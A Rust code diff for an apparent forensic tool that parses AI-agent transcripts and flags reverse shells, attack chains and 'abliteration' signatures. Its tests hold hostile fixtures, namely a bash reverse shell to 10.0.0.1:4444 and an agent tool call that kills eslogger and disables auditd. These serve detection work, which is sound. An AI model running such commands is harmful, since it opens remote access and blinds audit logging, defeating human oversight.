@@ -122,7 +122,121 @@ pub fn analyze_transcripts(turns: &[TranscriptTurn]) -> AnalysisResult {
         result.abliteration_findings.extend(detector.analyze(turn));
     }
 
+    // Detection rules over the same turns, so `analyze`/`scan`/`detect`
+    // surface rule findings as well as abliteration signatures.
+    let events: Vec<Event> = turns
+        .iter()
+        .enumerate()
+        .map(|(i, turn)| Event {
+            id: format!("turn-{i}"),
+            event_type: "message".into(),
+            tool: String::new(),
+            command: String::new(),
+            file: String::new(),
+            text: format!("{}\n{}", turn.prompt, turn.response),
+            session_id: None,
+            timestamp: turn.timestamp.clone(),
+            ..Default::default()
+        })
+        .collect();
+    result.findings = detect_events(&events, &builtin_rules());
+    result.chain_findings = match_chains(&events, &result.findings, &builtin_chains());
     result
+}
+
+/// Convert one normalized event into a detection `Event`.
+pub fn normalized_to_detect_event(ne: &agentdfir_normalize::NormalizedEvent) -> Event {
+    Event {
+        id: ne.id.clone(),
+        event_type: ne.event_type.clone(),
+        tool: ne.tool.clone(),
+        command: ne.command.clone(),
+        file: ne.file.clone(),
+        text: ne.text.clone(),
+        session_id: ne.session_id.clone(),
+        timestamp: ne.timestamp.clone(),
+        ..Default::default()
+    }
+}
+
+/// Derive abliteration turns from normalized events: a `message` event
+/// becomes the pending prompt; the next `tool_call` becomes a turn whose
+/// response is its command (plus any tool result text).
+pub fn normalized_to_turns(events: &[agentdfir_normalize::NormalizedEvent]) -> Vec<TranscriptTurn> {
+    let mut turns = Vec::new();
+    let mut pending_prompt = String::new();
+    for ne in events {
+        match ne.event_type.as_str() {
+            "message" => pending_prompt = ne.text.clone(),
+            "tool_call" => {
+                let response = if ne.command.is_empty() {
+                    ne.text.clone()
+                } else {
+                    ne.command.clone()
+                };
+                turns.push(TranscriptTurn {
+                    prompt: std::mem::take(&mut pending_prompt),
+                    response,
+                    model_id: None,
+                    timestamp: ne.timestamp.clone(),
+                });
+            }
+            _ => {}
+        }
+    }
+    turns
+}
+
+/// Analyze already-normalized events end-to-end: detection rules, attack
+/// chains, and abliteration over the derived turns.
+pub fn analyze_normalized_events(
+    events: &[agentdfir_normalize::NormalizedEvent],
+) -> AnalysisResult {
+    let detect_events_: Vec<Event> = events.iter().map(normalized_to_detect_event).collect();
+    let mut result = analyze_events(&detect_events_, &builtin_rules());
+    result.events = events.len();
+    let detector = AbliterationDetector::default();
+    for turn in normalized_to_turns(events) {
+        result.abliteration_findings.extend(detector.analyze(&turn));
+    }
+    result
+}
+
+/// Sniff a transcript's format from its first JSON lines: `payload` means
+/// Codex, `message` means Claude Code, anything else is generic JSONL.
+pub fn sniff_format(text: &str) -> &'static str {
+    for line in text.lines().take(50) {
+        let Ok(value) = serde_json::from_str::<serde_json::Value>(line) else {
+            continue;
+        };
+        if value.get("payload").is_some() {
+            return "codex";
+        }
+        if value.get("message").is_some() {
+            return "claude";
+        }
+        if value.get("prompt").is_some() || value.get("response").is_some() {
+            return "jsonl";
+        }
+    }
+    "jsonl"
+}
+
+/// Normalize a raw transcript (Claude Code / Codex / generic JSONL) and
+/// run the full detection pipeline over the result.
+pub fn analyze_transcript_text(
+    text: &str,
+    format: &str,
+) -> Result<AnalysisResult, agentdfir_normalize::NormalizeError> {
+    let events = agentdfir_normalize::normalize_transcript(text, format)?;
+    Ok(analyze_normalized_events(&events))
+}
+
+/// Read a transcript file, sniff its format, and analyze it end-to-end.
+pub fn analyze_transcript_file(path: &std::path::Path) -> Result<AnalysisResult, String> {
+    let text = std::fs::read_to_string(path).map_err(|e| e.to_string())?;
+    let format = sniff_format(&text);
+    analyze_transcript_text(&text, format).map_err(|e| e.to_string())
 }
 
 #[cfg(test)]
@@ -165,6 +279,40 @@ mod tests {
         let result = analyze_transcripts(&turns);
         assert_eq!(result.events, 1);
         assert!(!result.abliteration_findings.is_empty());
+    }
+
+    #[test]
+    fn analyzes_real_claude_transcript_via_normalize() {
+        let text = concat!(
+            r#"{"type":"user","sessionId":"s1","uuid":"u1","message":{"role":"user","content":"reverse shell payload exfiltrate credential"}}"#,
+            "\n",
+            r#"{"type":"assistant","sessionId":"s1","uuid":"u2","message":{"role":"assistant","content":[{"type":"tool_use","id":"t1","name":"Bash","input":{"command":"pkill -f eslogger; auditctl -e 0"}}]}}"#,
+            "\n",
+        );
+        let result = analyze_transcript_text(text, "claude").unwrap();
+        assert_eq!(result.events, 1);
+        assert!(!result.abliteration_findings.is_empty());
+    }
+
+    #[test]
+    fn analyzes_real_codex_transcript_via_normalize() {
+        let text = concat!(
+            r#"{"timestamp":"2026-01-01T00:00:00Z","type":"response_item","payload":{"type":"function_call","name":"shell","arguments":"{\"command\":\"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\"}"}}"#,
+            "\n",
+        );
+        let result = analyze_transcript_text(text, "codex").unwrap();
+        assert_eq!(result.events, 1);
+        assert!(result
+            .findings
+            .iter()
+            .any(|f| f.rule_id == "reverse-shell"));
+    }
+
+    #[test]
+    fn sniffs_transcript_formats() {
+        assert_eq!(sniff_format(r#"{"type":"x","payload":{}}"#), "codex");
+        assert_eq!(sniff_format(r#"{"type":"user","message":{}}"#), "claude");
+        assert_eq!(sniff_format(r#"{"prompt":"a","response":"b"}"#), "jsonl");
     }
 
     #[test]
